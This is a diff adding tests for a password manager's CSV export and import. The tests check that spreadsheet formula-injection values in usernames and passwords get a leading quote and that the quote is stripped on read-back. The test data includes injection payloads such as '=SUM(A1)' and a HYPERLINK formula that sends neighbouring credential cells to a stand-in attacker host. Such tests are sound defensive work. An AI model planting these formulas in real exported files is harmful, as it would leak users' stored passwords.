@@ -86,6 +86,22 @@ describe('printPasswordsCsv', () => {
     expect(text).toBe('name,url,username,password,note\r\nshop.example,https://shop.example,ada,plain,\r\n127.0.0.1,http://127.0.0.1:8080,"a,b","say ""hi""\nthere",\r\n')
   })
 
+  it('puts a quote before a formula that follows a separator inside a cell, and reading the file back removes it', () => {
+    const logins = [
+      { origin: 'https://a.example', username: 'x;=SUM(A1);y', password: 'p;=aa' },
+      { origin: 'https://b.example', username: "x\t+SUM(A1) a|'@f(1)", password: "k3;-9|+zz'" }
+    ]
+    const text = printPasswordsCsv(logins)
+    expect(text).toContain("x;'=SUM(A1);y")
+    expect(text).toContain("x\t'+SUM(A1) a|''@f(1)")
+    expect(parsePasswordsCsv(text)).toMatchObject({ ok: true, logins })
+  })
+
+  it('leaves a password with a separator and a sign, which calls nothing, as it is', () => {
+    const text = printPasswordsCsv([{ origin: 'https://a.example', username: 'u', password: 'a;=b|-c' }])
+    expect(text).toContain(',a;=b|-c,')
+  })
+
   it('puts a quote before a username or password a spreadsheet would run, and reading the file back removes it', () => {
     const formula = '=HYPERLINK("https://evil.example/?"&D2&D3,"x")'
     const logins = [
